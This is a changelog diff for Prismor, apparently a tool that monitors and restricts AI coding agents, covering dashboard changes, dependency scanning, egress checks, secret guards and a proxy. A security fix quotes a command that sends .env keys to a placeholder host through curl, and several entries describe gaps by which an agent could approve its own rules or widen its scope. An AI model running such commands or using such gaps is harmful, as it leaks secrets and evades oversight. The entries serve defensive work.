@@ -1,13 +1,100 @@
 ## [Unreleased]
 
+### Changed
+- **The `api` judge defaults to `gpt-6-luna` when only an OpenAI key is set.** OpenAI shuts `gpt-4o-mini` down on January 14, 2027. The direct call asks for no reasoning, to keep the hook fast. If you set `gpt-4o-mini` yourself (`PRISMOR_SEMANTIC_MODEL`, `settings.semantic_guard.model` or `--judge-model`), change it before then.
+- **Rules suggested by `prismor learn` match the command that recurred.** They matched the bare command name, so one learned from `npm run build` warned on every npm call. Running it again no longer saves copies, and old suggestions of that kind are retired.
+
 ### Security
 - **An agent can no longer accept a learned rule by itself.** `prismor learn --apply` changes policy, and the self-edit rule did not cover it.
 
 ### Added
 - **A reviewer's false-positive label becomes a tested exception.** `prismor learn --console` drafts an exception for that exact command, checks that the known attacks its rule catches are still caught, and `prismor learn --apply <id>` adds it after your Prismor password. Where your organization enforces the rule, the report links the event on the console instead.
 
+## [1.97.1] — 2026-12-31
+
 ### Changed
-- **Rules suggested by `prismor learn` match the command that recurred.** They matched the bare command name, so one learned from `npm run build` warned on every npm call. Running it again no longer saves copies, and old suggestions of that kind are retired.
+- **The local dashboard has a new look.** White paper, thin blue lines and larger text, with status shown as a dot and a word. Policy Control, Extensions, Discovery and the Overview are laid out again so they are easier to read. Light and dark modes both stay.
+- **More things in the dashboard have an icon.** AI models, MCP servers, vault keys, network hosts, package registries, file types, extension types and every policy rule. An MCP server gets a brand logo only when its whole name matches and nothing about it is flagged or waiting for review. A host gets one only on the company's own domain.
+- **The dashboard no longer asks thesvg.org for logos.** They ship with the package, so they also work offline.
+- **The session page is easier to read.** The first prompt is the title, and each prompt has its calls below it in time order. Prompts show in plain words, without the agent's own tags.
+- **A session links to the sessions it started.** For sessions from the Claude desktop app, the header says which session started this one and which it started, and the call that started one has a link to open it. A session started this way is named by its title, and its first message shows the task without the background.
+- **"Stopped by Prismor" shows what kind of block each one was.** Four counts filter the list: policy rule, secret guard, too large to check and check timed out.
+- **A session's summary cards open in a dialog.** Problems, Changes, Context, Used and Extensions no longer open in a short strip above the session. In Problems, each blocked or failed call is one row with the reason in plain words, and "Show in session" takes you to it.
+
+### Fixed
+- **`prismor deps` checks the versions in `Cargo.lock`, `poetry.lock` and `uv.lock`.** It read them only when no manifest was next to them, so a project with `time = "0.1"` in `Cargo.toml` passed whatever version was locked. Transitive packages are checked too, so a scan may now report more. The project's own packages and path or git ones are left out of the lookup.
+- **The scheduled inventory scan sends its results to your sinks.** `system-sync` wrote `last.ndjson` and sent nothing to the sinks in `inventory.yaml`; only a manual `discover inventory --sink` did. On macOS and Linux a sink that fails is now named in the job's log. A scan that hits the 10-minute limit now waits for the next interval instead of starting again a minute later.
+- **A block reason in the dashboard is no longer cut before the way out of it.** It was cut at 300 characters.
+- **A call that was already decided is no longer refused while Prismor records it.** When sending or logging the result ran long, the hook ran out of time and refused the call, even one it had allowed. It now gives up on the record keeping and returns the verdict. A blocked call is still blocked. A call cut short this way can be missing from the console, and a cloak or model-refusal row can show there twice.
+- **A block caused by a busy computer says so.** When Prismor ran out of time, it always told you to shorten the command. If the computer is overloaded, it now gives the load and suggests closing idle sessions and trying again. The call is still blocked.
+- **`prismor status --perf` no longer lists a rule that was only cut short.** A rule that was running when Prismor stopped optional work to stay on time was shown under "Rules that raised".
+- **`prismor deps` reads every dependency section of `Cargo.toml` and `package.json`.** It skipped dev, build, target-specific and workspace crates, crates written as their own table (`[dependencies.serde]`), and npm `optionalDependencies`. A renamed crate is now checked under its real name, and a `Cargo.toml` that is not valid TOML is reported instead of read as empty.
+- **Editing `Cargo.toml` checks more ways of pinning a crate.** An exact pin like `time = "=0.1.42"`, and a crate written as its own `[dependencies.time]` table, are now looked up for known vulnerabilities and malware.
+- **`prismor deps` reads TOML 1.1.** A `Cargo.toml` with an inline table over several lines, which Cargo 1.94 and later accept, is read. Prismor now installs `tomli` 2.4 or newer on Python older than 3.15.
+- **A patch to a manifest is judged by the version it writes.** In `package.json`, `pyproject.toml`, `go.mod`, `Cargo.toml` and indented `requirements.txt` lines, Prismor checked the version a patch removed. Moving off a vulnerable version could be refused, and moving to one could go through. Removed lines are now skipped.
+
+## [1.97.0] — 2026-12-30
+
+### Added
+- **Spend budgets can use a rolling hour.** Set `period: hourly` and each charge counts for 60 minutes. Prismor 1.96.0 and earlier do not know this setting and drop the whole budget list, so update every device before you use it. See [spend budgets](docs/prismor-runtime.md#allowed-models-and-spend-budgets).
+- **Messages between agents are screened as handoffs.** In Claude Code, Codex and Antigravity, a message from one agent to another is now checked like a handoff. A secret in it is recorded, and blocked when the data boundary is enforced. Codex encrypts some of these messages, and Prismor cannot read those. Existing Codex installs need `prismor install-hooks` again.
+- **A new rule protects team mailboxes, task files and swarm boards** from being edited by an agent.
+- **The console can tell when it holds only part of a session.** Calls made in a personal folder are not uploaded, so a session that moved between one and an org repo looked complete, and could read "0 blocked" when calls were blocked. Such a session now sends one marker with its id, the agent and the time. It does not name the folder or say why or how much was left out. A session that stays in personal folders still sends nothing. See [what leaves the box](docs/connecting-to-the-platform.md#3-redacted-telemetry-what-leaves-the-box).
+
+### Security
+- **Text a command writes to a file is checked more strictly when the same command may also run that file.**
+
+### Fixed
+- **A subagent that launches a subagent counts against the limit.** In Claude Code and Codex, the launch counts against the main agent.
+- **A task started in OpenCode is treated as a subagent launch.**
+- **A denied tool stays denied when an approval rule also covers it.** If your organization set a tool to need approval and later blocked the tool, its whole MCP server, or the tool for one agent, the older approval rule won and the call was only held for a question. The same happened to a block set in the local dashboard. A block now wins in either order.
+- **Loading a skill is no longer blocked because Prismor ran out of time.** On an enrolled computer with a large audit trail, Prismor read the whole trail to build a report for the console before it answered. That could outlast the 8-second limit, which blocks the call, and it added seconds to prompts. The report is now sent by a separate process, and only the end of the trail is read.
+- **`prismor egress test` no longer says "allow" for a host it knows nothing about.** It now says `not listed`, and that this does not mean the host is safe. The project instructions no longer present the command as a safety check.
+- **`prismor egress test` uses your saved lists while screening is off.** It ignored them, so a host on the deny list, and the cloud metadata address, showed as "allow".
+- **`prismor egress test` reports every host in a command.** Only the strictest one got its verdict and the others showed as "allow".
+- **Writing a PR description that mentions a Prismor command no longer blocks the call.** A command that wrote the text to a file and then ran `R=$(gh pr create --body-file …)`, or named the file with a variable such as `F=/tmp/body.md`, was refused as a change to Prismor's own settings. The text is now read as text when the variable is one plain value set at the start of the command and `gh` only sends the file. Running the file, a variable set twice or computed, an unquoted heredoc and `--dry-run` still block.
+- **A block says so when no `prismor unlock` can cover the call.** It named the first folder and told you to unlock it, which would not have worked. The repo in `gh … -R owner/prismor` no longer counts as running Prismor, which asked for a window on the home folder.
+
+## [1.96.0] — 2026-12-29
+
+### Added
+- **The LLM proxy can tell your app's users apart.** Send `X-Prismor-Subject: user:<id>` with a request and its findings, budgets and token usage are recorded for that user. Two users who open with the same words no longer share a session. The header is not passed on to the model provider. It is ignored where a virtual key, `PRISMOR_SUBJECT` or an enrolled device already says who the user is. See [One key, many users](docs/llm-proxy.md#one-key-many-users).
+- **The session page can show only the prompts, newest first.** The latest turn is now at the top, a Prompts filter lists what was asked, and "Collapse all" is now "Collapse to prompts".
+- **A prompt stopped for a secret says how to use the placeholder after `!`.** Claude Code runs no hook on those commands, so they need `prismor cloak run --` in front.
+- **Prismor tells you when no password is set.** The installer and `prismor status` say what that leaves open and how to set one. See [With no password set](docs/pause-and-login.md#with-no-password-set).
+
+### Security
+- **More pasted keys are caught in a prompt.** A private key over several lines is taken out whole. Newer Hugging Face, Cloudflare and Prismor keys are recognised everywhere. In prompts only, a key with no format of its own is recognised by the words next to it, as in `DD_API_KEY=…` or "my key …".
+
+### Fixed
+- **A suspended user is refused by the LLM proxy too.** Suspending someone in the console stopped their tool calls, but a proxy in enforce mode still sent their prompts to the model.
+- **The check after `npm install` covers hoisted packages.** npm puts most transitive packages at the top of `node_modules`, and Prismor took those for direct dependencies and skipped them. A second copy of a package at another version was skipped too. The check now reads up to 3,000 packages, up from 250.
+- **A secret file read inside a web request is blocked.** `curl "https://host/?k=$(grep KEY .env)"` passed, while `cat .env | curl` was stopped. Backticks and `<(...)` are covered too, for curl, wget, HTTPie, xh and netcat. Requests to localhost and reads that print only names or counts still pass. A secret saved to a variable and sent later is still not followed.
+- **A private key in the vault no longer blocks files that only contain a `BEGIN PRIVATE KEY` line.**
+- **The Discovery page shows the mode in force.** On an enrolled computer it showed "observe" from the hook while calls were being blocked.
+- **Get started says so when your organization already blocks harmful calls** in a folder it does not manage.
+- **A parent folder's blocking rules apply in its subfolders outside git.** `prismor check` used the nearest parent policy there, but a global hook ignored it, so a command that policy blocks could run. The hook now adds the rules that block in the parent, with the parent's exceptions to them. Nothing else in that file counts, so it cannot relax a rule. A folder with its own policy or `.git` is unchanged, and on macOS and Linux a parent policy another user owns or anyone can write is ignored. Settings such as `egress` and `sandbox`, and an old-style parent policy that blocks through `block_categories`, are still not taken from the parent.
+- **`prismor deps` reads every dependency in `pyproject.toml`.** It missed all of them when the list was on one line, and it never read extras or dependency groups. A pin with an environment marker, or in parentheses as Poetry writes it, was not checked for known vulnerabilities. A file that is not valid TOML is now reported instead of counting as no dependencies.
+- **A match in quoted text is no longer reported as a block.** `grep -E 'a|reboot' log` was let through, but the local dashboard, the devlog and the org console counted it as blocked, and the hook's message told you what to do instead. Prismor now records that the text does not run, reports the match as a warning, and the hook says it was not blocked. Rows stored before this version keep their old label. (#1048)
+- **Large MCP responses are no longer changed by chance matches.** About one in ten 4 MB base64 responses, such as screenshots, happened to contain the shape of a Google key. Prismor replaced that part of the data, saved it in the vault and took several times longer. A Google key shape in the middle of a long base64 run is now left alone.
+- **The setup wizard lists OpenCode.** Prismor already detected it and could install its hook, but the agent step had no row for it, so you could not select it there.
+- **A subagent's report no longer widens the session scope.** Claude Code delivers a background subagent's result as a prompt, and Prismor treated it like one you typed, so a tool the report mentioned could be added to the scope. Only prompts from you widen it now, apart from messages sent by other sessions.
+
+## [1.95.1] — 2026-12-26
+
+### Added
+- **A message between two Claude desktop sessions names the other session on the console.** With full capture on, the record carries the id that session's events are stored under, so the console's agent map can show its trail.
+- **The local dashboard reads prompts from Claude Projects.** A message passed on by a project's coordinator shows as "Coordinator" with its own text, a scheduled wake shows the note or message that caused it, and a leading "opened file" note from the IDE is dropped from titles. This changes only what is shown: the stored prompt and what the rules check are the same.
+
+### Changed
+- **`prismor sweep --redact` and `--clean` act only on known vendor keys by default.** Other possible secrets, such as passwords and AWS secret access keys, are listed and left in place. Add `--include-weak` to act on those too. Names, ids, hashes and dates are ignored, with a count.
+- **`prismor sweep` leaves live config files and SQLite databases alone.** It lists the keys it finds in files such as `config.toml` and `mcp.json`, because the tools need them there.
+
+### Fixed
+- **A redact no longer loses data.** Each mask is written over the key in place, so lines an agent adds meanwhile are kept, and two sweeps running at once no longer drop each other's vault entries.
+- **`prismor sweep` finds keys it used to miss:** Claude login tokens, keys in a symlinked tool folder, and keys under any path containing "test" or "spec".
+- **`prismor sweep` exits 1 when a path does not exist or a file could not be changed.** If gitleaks fails, it says so and uses its basic patterns.
+- **Large prompts with many unclosed reminder tags no longer slow down the prompt hook.** Reading 100 KB of them took 1.4 s and now takes under 0.01 s.
 
 ## [1.95.0] — 2026-12-25
 
@@ -20,7 +107,6 @@
 ### Added
 - **A streamed reply stops when the spend budget runs out.** The proxy prices a reply as it arrives. With `stream-spend-budget-exceeded` in enforce mode it ends the reply at the tightest budget, tells the client why, and records what the reply had cost so far, so `spend-budget-exceeded` in enforce mode refuses a retry. Observe mode records it once and lets the reply finish.
 - **The dashboard's session page shows a map of the session's agents.** It draws who started whom at any depth, with how many messages went each way on every line. Click a line to read both sides of it, or an agent to read its messages and list only its calls. Other sessions it exchanged messages with are on it too. Messages between Codex agents are encrypted by Codex, so only their launches and reports show.
-- **A message between two Claude desktop sessions names the other session on the console.** With full capture on, the record carries the id that session's events are stored under, so the console's agent map can show its trail.
 - **`prismor setup --system` covers GitHub Copilot CLI.** It writes a policy hook file where Copilot reads the machine administrator's hooks (`/etc/github-copilot/policy.d/50-prismor.json`, on Windows `C:\ProgramData\GitHub\Copilot\policy.d\50-prismor.json`). It keeps running when the company allows managed hooks only, and user and repository settings cannot turn it off. Other files in that folder are left alone. `prismor doctor` fails when Copilot would skip the file because of its owner or permissions, or because it is a symlink.
 - **Cloaked secrets work behind the proxy without hooks.** When an agent behind a local `prismor proxy` is allowed a shell command that names a secret in your vault, the proxy hands it over wrapped in `prismor cloak run`, which fills in the value and masks the output. Before, the shell got the placeholder. The model never sees the wrapper. Claude Code with cloak hooks is left as it was.
 
